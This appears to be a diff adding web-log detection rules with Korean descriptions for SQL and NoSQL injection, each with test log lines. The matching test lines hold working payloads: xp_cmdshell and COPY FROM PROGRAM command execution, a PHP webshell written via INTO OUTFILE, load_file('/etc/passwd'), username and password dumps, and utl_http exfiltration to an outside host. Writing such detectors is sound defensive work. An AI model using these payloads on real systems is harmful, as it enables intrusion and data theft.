+  title: SQL 키워드와 함께 쓰인 16진수 문자열 (0x...) 인젝션
+  description: 따옴표 필터를 피하려고 문자열을 0x61646d696e 처럼 16진수로 바꿔 SQL 문에 넣는 기법.
+  level: medium
+  detection:
+    sel: {c-uri|re: '(?i)\b(select|union|where|and|or|concat|unhex|values|like|into)\b[^&]{0,30}\b0x[0-9a-f]{6,}\b'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /item?id=1+union+select+1,0x61646d696e3a3a HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /u?name=x''+or+username=0x61646d696e-- HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /theme?color=0xff00ff&mode=dark HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /tx?hash=0x5aeda56215b167893e80b4fe645ba6d5bab767de HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-char-function-concat
+  title: char() 숫자 나열로 문자열을 만드는 SQL 인젝션
+  description: char(97,100,109) 나 chr(65)||chr(66) 처럼 문자 코드로 문자열을 조립해 따옴표 필터를 피하는 기법.
+  level: medium
+  detection:
+    sel: {c-uri|re: '(?i)\bchar\s*\(\s*\d{2,3}\s*(,\s*\d{2,3}\s*){2,}\)|\bchr\s*\(\s*\d{2,3}\s*\)\s*(\|\||\+|&)\s*chr\s*\('}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /item?id=1+union+select+char(97,100,109,105,110) HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /i?id=1''||chr(65)||chr(66)-- HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /tools/ascii?char=65 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api/emoji?code=char(9731) HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-mssql-xp-cmdshell
+  title: MSSQL xp_cmdshell 로 운영체제 명령 실행 시도
+  description: SQL 인젝션으로 MSSQL 의 xp_cmdshell 을 호출해 서버에서 직접 윈도우 명령을 실행하려는 매우 위험한 시도.
+  level: critical
+  tags: [attack.execution, attack.t1059.003]
+  detection:
+    sel: {c-uri|re: '(?i)\bxp_cmdshell\b'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /a.asp?id=1;exec+master..xp_cmdshell+''whoami''-- HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /a.asp?id=1;EXEC+sp_configure+''xp_cmdshell'',1 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=cmdshell+guide HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-mssql-dangerous-procs
+  title: MSSQL 위험 저장 프로시저(sp_OACreate, xp_dirtree 등) 호출
+  description: sp_oacreate, xp_dirtree, xp_regread, openrowset 같은 MSSQL 확장 기능을 SQL 인젝션으로 불러 명령 실행·파일 접근·외부 접속을 하려는 시도.
+  level: high
+  tags: [attack.execution, attack.t1059]
+  detection:
+    sel: {c-uri|re: '(?i)\b(sp_oacreate|sp_oamethod|xp_dirtree|xp_fileexist|xp_regread|xp_regwrite|xp_servicecontrol|openrowset|opendatasource)\s*[(''\s]'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /a.asp?id=1;exec+master..xp_dirtree+''\\198.51.100.9\a''-- HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /a.asp?id=1;declare+@o+int;exec+sp_oacreate+''wscript.shell'',@o+out-- HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /kb?q=xp_dirtree HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-into-outfile
+  title: INTO OUTFILE/DUMPFILE 로 서버에 파일을 쓰는 SQL 인젝션
+  description: SQL 인젝션 결과를 into outfile 로 웹 폴더에 저장해 웹셸을 만들려는 시도. 서버 장악으로 이어진다.
+  level: critical
+  tags: [attack.persistence, attack.t1505.003]
+  detection:
+    sel: {c-uri|re: '(?i)\binto\s+(outfile|dumpfile)\s+[''\"0]'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /item?id=1+union+select+''<?php+system($_GET[c]);?>''+into+outfile+''/var/www/html/s.php''-- HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=mysql+into+outfile+permission HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-load-file
+  title: load_file() 로 서버 파일을 읽는 SQL 인젝션
+  description: MySQL 의 load_file 함수로 /etc/passwd, 설정 파일 같은 서버 파일을 DB 를 통해 읽어 내려는 시도.
+  level: high
+  tags: [attack.collection, attack.t1005]
+  detection:
+    sel: {c-uri|re: '(?i)load_file\s*\(\s*([''\"]|0x|char\s*\()'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /item?id=1+union+select+load_file(''/etc/passwd''),2-- HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=load_file+privilege HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-fingerprint-functions
+  title: DB 버전·계정 정보를 묻는 SQL 함수 주입
+  description: '@@version, version(), user(), database() 등을 SQL 문 안에서 호출해 DB 종류와 계정을 확인하려는 시도.'
+  level: medium
+  detection:
+    sel: {c-uri|re: '(?i)(@@(version|datadir|hostname|basedir|servername)\b|\b(select|concat|union|and|or)\b[^&]{0,40}\b(version|database|user|current_user|session_user|schema|system_user)\s*\(\s*\))'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /item?id=1+and+1=(select+@@version) HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /item?id=-1+union+select+concat(user(),0x3a,database()) HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api/version HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /help?q=current_user+and+groups HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-aggregate-dump
+  title: group_concat/string_agg 로 여러 행을 한꺼번에 빼내는 SQL 인젝션
+  description: group_concat, string_agg, listagg 로 여러 줄의 데이터(아이디·비밀번호 등)를 한 칸에 이어 붙여 한 번에 유출하려는 시도.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)\b(group_concat|string_agg|listagg|xmlagg)\s*\(\s*\w'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /item?id=-1+union+select+1,group_concat(username,0x3a,password)+from+users-- HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=group_concat+limit HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-oracle-oob
+  title: 오라클 외부 통신 함수(utl_http 등)를 이용한 데이터 유출
+  description: utl_http.request, utl_inaddr.get_host_address, httpuritype 으로 DB 서버가 공격자 서버에 접속하게 해 데이터를 밖으로 보내는 기법.
+  level: high
+  tags: [attack.exfiltration, attack.t1048]
+  detection:
+    sel: {c-uri|re: '(?i)\b(utl_http\.request|utl_inaddr\.get_host_(address|name)|httpuritype\s*\(|dbms_ldap\.init)\s*\('}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /item?id=1+and+1=utl_http.request(''http://198.51.100.9/''||(select+user+from+dual)) HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /kb?q=utl_http+acl HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-postgres-copy-program
+  title: PostgreSQL COPY ... PROGRAM 으로 명령을 실행하는 SQL 인젝션
+  description: PostgreSQL 의 COPY TO/FROM PROGRAM 기능을 이용해 DB 서버에서 운영체제 명령을 실행하려는 시도.
+  level: critical
+  tags: [attack.execution, attack.t1059.004]
+  detection:
+    sel: {c-uri|re: '(?i)\bcopy\s+\(?.{0,80}\b(to|from)\s+program\s+'''}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api?id=1;COPY+cmd_exec+FROM+PROGRAM+''id'';-- HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=copy+from+program+manual HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-nosql-operator
+  title: MongoDB 연산자($ne, $gt, $where)를 이용한 NoSQL 인젝션
+  description: password[$ne]=x 처럼 파라미터에 MongoDB 연산자를 넣어 비밀번호 확인을 우회하거나 원하는 데이터를 조회하려는 시도.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)\[\s*\$(ne|gt|gte|lt|lte|regex|where|nin|in|exists|eq|or|expr)\s*\]|[?&]\$where='}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /login?user=admin&password[$ne]=x HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api/users?name[$regex]=.* HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /shop?price[min]=1000&price[max]=5000 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /pay?amount=$100 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-payload-in-useragent
+  title: User-Agent 헤더에 넣은 SQL 인젝션
+  description: 브라우저 정보(User-Agent) 칸에 SQL 구문을 넣어, 접속 기록을 DB 에 저장하는 프로그램을 노리는 공격.
+  level: high
+  detection:
+    sel: {c-useragent|re: '(?i)(''\s*(or|and)\s+[''\d]|\bunion\s+(all\s+)?select\b|\bsleep\s*\(\s*\d|waitfor\s+delay|benchmark\s*\(\s*\d)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET / HTTP/1.1" 200 512 "-" "Mozilla/5.0'' or ''1''=''1"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET / HTTP/1.1" 200 512 "-" "x'' AND SLEEP(5)-- -"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET / HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Linux; Android 14; SM-S928N) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36"'}
